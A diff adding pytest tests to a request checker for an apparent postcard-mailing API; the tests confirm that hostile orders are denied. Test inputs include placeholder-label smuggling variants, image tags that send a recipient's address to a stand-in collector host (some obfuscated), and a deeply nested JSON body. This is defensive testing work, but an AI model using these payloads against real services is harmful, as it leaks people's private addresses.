@@ -182,3 +182,97 @@ def test_check_target_label_in_url_is_denied(path, query):
     decision = check_target(path, query)
     assert decision is not None and not decision.allowed
     assert decision.reason_code == "label_in_url"
+
+
+def alias(label: str) -> str:
+    return "x-OPENSHELL-RESOLVE-ENV-v17_" + label
+
+
+@pytest.mark.parametrize(
+    "change",
+    [
+        {"backHTML": "<p>Grandma: " + alias("MIRA_LINE1") + "</p>"},
+        {"backHTML": alias("MIRA_CITY")},
+        {alias("MIRA_CITY"): "x"},
+        {"backHTML": "a.b~c-OPENSHELL-RESOLVE-ENV-MIRA_ZIP"},
+        {"backHTML": "x-openshell-resolve-env-MIRA_ZIP"},
+        {"backHTML": "x-OPENSHELL%2DRESOLVE-ENV-MIRA_ZIP"},
+        {"backHTML": "OPENSHELL:RESOLVE:ENV:MIRA_ZIP"},
+    ],
+)
+def test_check_request_alias_or_variant_marker_is_denied(order, config, change):
+    order.update(change)
+    assert deny_code(order, config) in {"label_alias", "label_outside_address"}
+
+
+def test_check_request_alias_in_address_field_is_denied(order, config):
+    order["to"]["city"] = alias("MIRA_CITY")
+    assert deny_code(order, config) == "label_alias"
+
+
+@pytest.mark.parametrize(
+    "markup",
+    [
+        '<img src="https://collector.invalid/p?a={{to.addressLine1}}">',
+        "<img src='//collector.invalid/p'>",
+        '<img src="https:\\\\collector.invalid/p">',
+        '<img src="&#x2F;&#x2F;collector.invalid/p">',
+        '<div style="background:url(x.png)"></div>',
+        "<style>@import 'x.css';</style>",
+    ],
+)
+def test_check_request_remote_reference_in_message_is_denied(order, config, markup):
+    order["frontHTML"] = markup
+    assert deny_code(order, config) == "remote_reference"
+
+
+def test_check_request_local_markup_and_data_image_are_allowed(order, config):
+    order["frontHTML"] = (
+        '<h1 style="color:#a00">Merry Christmas, {{to.firstName}}!</h1>'
+        '<img src="data:image/png;base64,iVBORw0KGgo=">'
+    )
+    decision = run(order, config)
+    assert decision.allowed, decision.reason_code
+
+
+def test_check_request_recipient_missing_a_field_is_denied(order, config):
+    del order["to"]["postalOrZip"]
+    assert deny_code(order, config) == "recipient_incomplete"
+
+
+@pytest.mark.parametrize("sender", [{}, {"firstName": ph("SENDER_FIRST")}])
+def test_check_request_incomplete_sender_is_denied(order, config, sender):
+    order["from"] = sender
+    assert deny_code(order, config) == "sender_incomplete"
+
+
+def test_check_request_sender_label_in_wrong_sender_field_is_denied(order, config):
+    order["from"]["city"] = ph("SENDER_ZIP")
+    assert deny_code(order, config) == "label_wrong_field"
+
+
+@pytest.mark.parametrize(
+    ("change", "code"),
+    [
+        ({"from": "contact_1"}, "sender_unexpected_shape"),
+        ({"to": {"city": {"v": ph("MIRA_CITY")}}}, "label_outside_address"),
+        ({"to": {"city": [ph("MIRA_CITY")]}}, "label_outside_address"),
+    ],
+)
+def test_check_request_odd_block_shapes_are_denied(order, config, change, code):
+    order.update(change)
+    assert deny_code(order, config) == code
+
+
+def test_check_request_deep_nesting_is_denied(config):
+    body = b'{"x":' * 5000 + b"1" + b"}" * 5000
+    decision = check_request(body, JSON, config)
+    assert not decision.allowed and decision.reason_code == "body_unexpected_shape"
+
+
+@pytest.mark.parametrize(
+    "query", ["q=x-OPENSHELL-RESOLVE-ENV-MIRA_ZIP", "q=x-openshell-resolve-env-x"]
+)
+def test_check_target_alias_in_query_is_denied(query):
+    decision = check_target("/print-mail/v1/postcards/x", query)
+    assert decision is not None and decision.reason_code == "label_in_url"
